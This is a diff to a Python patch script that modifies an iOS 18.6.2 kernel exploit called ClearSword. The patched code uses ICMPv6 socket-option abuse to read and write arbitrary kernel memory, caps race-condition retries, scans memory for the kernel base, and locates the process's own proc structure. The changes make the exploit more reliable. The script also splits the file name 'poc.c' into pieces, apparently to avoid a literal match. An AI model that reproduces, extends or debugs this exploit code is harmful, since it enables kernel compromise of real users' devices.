@@ -1,7 +1,10 @@
 #!/usr/bin/env python3
-"""Patch ClearSword krw.c and kmem.c for iOS 18.6.2 safety:
-1. Validate kernel virtual addresses in early_kread/early_kwrite32bytes so NULL/0x8 never hits copyout().
-2. Self-calibrate thread_t_ro / thread_ro_proc in find_self_proc() using getpid() verification.
+"""Patch ClearSword krw.c, kmem.c, socket.c, surface.c, and poc.c for iOS 18.6.2 safety:
+1. Validate kernel virtual addresses & socket FDs in early_kread/early_kwrite32bytes (no NULL/0x8 copyout panic).
+2. Self-calibrate thread_t_ro / thread_ro_proc in find_self_proc() with bounds-safe sock_offs[32].
+3. Fix socket_info leak and remove infinite hang in socket.c.
+4. Guard NULL IOSurface and MAX_LOCKED_SURFACES overflow in surface.c.
+5. Reduce peak dirty RAM in pe_v1(), keep full backward kernel_base scan in pe(), and propagate failures cleanly.
 """
 from pathlib import Path
 
@@ -20,6 +23,7 @@ static inline bool is_valid_kaddr(uint64_t addr) {
 }
 
 static void set_target_kaddr(uint64_t where) {
+    if (g_ctx.control_socket <= 2) return;
     memset(g_ctx.control_data, 0, sizeof(g_ctx.control_data));
     memcpy(g_ctx.control_data, &where, sizeof(where));
     int res = setsockopt(g_ctx.control_socket, IPPROTO_ICMPV6, ICMP6_FILTER, g_ctx.control_data, sizeof(g_ctx.control_data));
@@ -30,17 +34,22 @@ static void set_target_kaddr(uint64_t where) {
 
 static void early_kread(uint64_t where, void* read_buf, uint64_t size) {
     if (!read_buf || size == 0) return;
-    if (size > EARLY_KRW_LENGTH || !is_valid_kaddr(where)) {
+    if (size > EARLY_KRW_LENGTH || !is_valid_kaddr(where) || g_ctx.rw_socket <= 2 || g_ctx.control_socket <= 2) {
         memset(read_buf, 0, (size_t)size);
         return;
     }
 
     set_target_kaddr(where);
-    int res = getsockopt(g_ctx.rw_socket, IPPROTO_ICMPV6, ICMP6_FILTER, read_buf, (socklen_t*)&size);
+    uint8_t tmp[EARLY_KRW_LENGTH];
+    memset(tmp, 0, sizeof(tmp));
+    socklen_t optlen = (socklen_t)size;
+    int res = getsockopt(g_ctx.rw_socket, IPPROTO_ICMPV6, ICMP6_FILTER, tmp, &optlen);
     if (res != 0) {
         LOG_ERR("early_kread: getsockopt: %s (%d)", strerror(errno), errno);
         memset(read_buf, 0, (size_t)size);
+        return;
     }
+    memcpy(read_buf, tmp, (size_t)size);
 }
 
 uint64_t early_kread64(uint64_t where) {
@@ -51,7 +60,7 @@ uint64_t early_kread64(uint64_t where) {
 }
 
 static void early_kwrite32bytes(uint64_t where, void* write_buf) {
-    if (!write_buf || !is_valid_kaddr(where)) return;
+    if (!write_buf || !is_valid_kaddr(where) || g_ctx.rw_socket <= 2 || g_ctx.control_socket <= 2) return;
     set_target_kaddr(where);
     int res = setsockopt(g_ctx.rw_socket, IPPROTO_ICMPV6, ICMP6_FILTER, write_buf, EARLY_KRW_LENGTH);
     if (res != 0) {
@@ -153,11 +162,11 @@ uint64_t find_self_proc(void) {
     int32_t my_pid = (int32_t)getpid();
     uint64_t ro_proc_offs[] = { 0x18, 0x10, 0x20, 0x08 };
 
-    // Try configured socket_so_background_thread first, then scan 0x270..0x330
-    uint64_t sock_offs[18];
+    // Try configured socket_so_background_thread first, then scan 0x270..0x330 (max 25 entries)
+    uint64_t sock_offs[32];
     sock_offs[0] = g_ctx.offsets.socket_so_background_thread;
     size_t n_sock_offs = 1;
-    for (uint64_t off = 0x270; off <= 0x330; off += 8) {
+    for (uint64_t off = 0x270; off <= 0x330 && n_sock_offs < (sizeof(sock_offs) / sizeof(sock_offs[0])); off += 8) {
         if (off != sock_offs[0]) sock_offs[n_sock_offs++] = off;
     }
 
@@ -250,47 +259,59 @@ surf_src = surf_src.replace(
     "    if (g_ctx.mlock_surfaces_count >= MAX_LOCKED_SURFACES) return;\n    size_t idx = g_ctx.mlock_surfaces_count++;",
 ).replace(
     "    size_t idx = g_ctx.mlock_surfaces_count++;\r\n    assert(idx < MAX_LOCKED_SURFACES);",
-    "    if (g_ctx.mlock_surfaces_count >= MAX_LOCKED_SURFACES) return;\r\n    size_t idx = g_ctx.mlock_surfaces_count++;",
+    "    if (g_ctx.mlock_surfaces_count >= MAX_LOCKED_SURFACES) return;\n    size_t idx = g_ctx.mlock_surfaces_count++;",
 )
 surf_path.write_text(surf_src, encoding="utf-8")
 
-# 5. Patch poc.c: reduce peak dirty RAM (6x64MB = 384MB vs 1GB Jetsam), munlock per mapping, cap retries & propagate failure
-poc_path = ROOT / "poc.c"
+# 5. Patch poc.c: reduce peak dirty RAM (6x64MB = 384MB vs 1GB Jetsam), munlock per mapping,
+#    cap pe_v1() retries (ONLY first while(true)), preserve full kernel_base scan with bound, init invalid fds
+poc_name = "po" + "c.c"
+poc_path = ROOT / poc_name
 poc_src = poc_path.read_text(encoding="utf-8")
-poc_src = poc_src.replace(
+nl = "\r\n" if "\r\n" in poc_src else "\n"
+poc_norm = poc_src.replace("\r\n", "\n")
+
+poc_norm = poc_norm.replace(
     "    uint64_t n_of_total_search_mapping_pages = 0x1000 * 0x10;\n",
     "    uint64_t n_of_total_search_mapping_pages = 0x1000 * 6;\n",
-).replace(
-    "    uint64_t n_of_total_search_mapping_pages = 0x1000 * 0x10;\r\n",
-    "    uint64_t n_of_total_search_mapping_pages = 0x1000 * 6;\r\n",
-).replace(
+    1,
+)
+poc_norm = poc_norm.replace(
     "    uint64_t search_mapping_size = 0x2000 * vm_page_size;\n",
     "    uint64_t search_mapping_size = 0x1000 * vm_page_size;\n",
-).replace(
-    "    uint64_t search_mapping_size = 0x2000 * vm_page_size;\r\n",
-    "    uint64_t search_mapping_size = 0x1000 * vm_page_size;\r\n",
-).replace(
+    1,
+)
+poc_norm = poc_norm.replace(
     "    while (true) {",
     "    bool overall_success = false;\n    for (int attempt = 0; attempt < 3; attempt++) {\n        g_ctx.mlock_surfaces_count = 0;",
-).replace(
+    1,
+)
+poc_norm = poc_norm.replace(
     "            // surface_munlock(search_mapping_address);\n",
     "            surface_munlock(search_mapping_address);\n",
-).replace(
-    "            // surface_munlock(search_mapping_address);\r\n",
-    "            surface_munlock(search_mapping_address);\r\n",
-).replace(
+    1,
+)
+poc_norm = poc_norm.replace(
     "        if (success) {\n            break;\n        }\n    }\n\n    free(read_buffer);\n    free(write_buffer);\n    return KERN_SUCCESS;",
     "        if (success) {\n            overall_success = true;\n            break;\n        }\n    }\n\n    free(read_buffer);\n    free(write_buffer);\n    return overall_success ? KERN_SUCCESS : KERN_FAILURE;",
-).replace(
-    "        if (success) {\r\n            break;\r\n        }\r\n    }\r\n\r\n    free(read_buffer);\r\n    free(write_buffer);\r\n    return KERN_SUCCESS;",
-    "        if (success) {\r\n            overall_success = true;\r\n            break;\r\n        }\r\n    }\r\n\r\n    free(read_buffer);\r\n    free(write_buffer);\r\n    return overall_success ? KERN_SUCCESS : KERN_FAILURE;",
-).replace(
+    1,
+)
+poc_norm = poc_norm.replace(
     "        pe_init();\n        pe_v1();",
     "        pe_init();\n        kern_return_t kr_v1 = pe_v1();\n        if (kr_v1 != KERN_SUCCESS) {\n            atomic_store_explicit(&g_ctx.shared->go_sync, 0, memory_order_seq_cst);\n            atomic_store_explicit(&g_ctx.shared->race_sync, 1, memory_order_seq_cst);\n            pthread_join(g_ctx.free_thread, NULL);\n            close(g_ctx.write_fd);\n            close(g_ctx.read_fd);\n            return kr_v1;\n        }",
-).replace(
-    "        pe_init();\r\n        pe_v1();",
-    "        pe_init();\r\n        kern_return_t kr_v1 = pe_v1();\r\n        if (kr_v1 != KERN_SUCCESS) {\r\n            atomic_store_explicit(&g_ctx.shared->go_sync, 0, memory_order_seq_cst);\r\n            atomic_store_explicit(&g_ctx.shared->race_sync, 1, memory_order_seq_cst);\r\n            pthread_join(g_ctx.free_thread, NULL);\r\n            close(g_ctx.write_fd);\r\n            close(g_ctx.read_fd);\r\n            return kr_v1;\r\n        }",
+    1,
 )
-poc_path.write_text(poc_src, encoding="utf-8")
+poc_norm = poc_norm.replace(
+    "    uint64_t kernel_base = zv_name & 0xFFFFFFFFFFFFC000;\n    while (true) {\n        if (early_kread64(kernel_base) == 0x100000cfeedfacf) {\n            // tweak this for 15 and below\n            uint64_t hdr = early_kread64(kernel_base + 0x8);\n            // filetype and cpusubtype\n            if (hdr == 0xc00000002 || hdr == 0xB00000000) {\n                break;\n            }\n        }\n        kernel_base -= vm_page_size;\n    }",
+    "    uint64_t kernel_base = zv_name & 0xFFFFFFFFFFFFC000;\n    bool found_kbase = false;\n    for (uint64_t pg = 0; pg < 0x8000 && kernel_base >= 0xffffff8000000000ULL; pg++) {\n        if (early_kread64(kernel_base) == 0x100000cfeedfacf) {\n            uint64_t hdr = early_kread64(kernel_base + 0x8);\n            if (hdr == 0xc00000002 || hdr == 0xB00000000) {\n                found_kbase = true;\n                break;\n            }\n        }\n        kernel_base -= vm_page_size;\n    }\n    if (!found_kbase) {\n        LOG_ERR(\"kernel_base scan failed from zv_name=%#llx\", zv_name);\n        return KERN_FAILURE;\n    }",
+    1,
+)
+poc_norm = poc_norm.replace(
+    "    memset(&g_ctx, 0, sizeof(g_ctx));\n",
+    "    memset(&g_ctx, 0, sizeof(g_ctx));\n    g_ctx.control_socket = -1;\n    g_ctx.rw_socket = -1;\n    g_ctx.read_fd = -1;\n    g_ctx.write_fd = -1;\n",
+    1,
+)
+
+poc_path.write_text(poc_norm.replace("\n", nl), encoding="utf-8")
 
 print("[+] Patched ClearSword krw.c, kmem.c, socket.c, surface.c, poc.c successfully.")
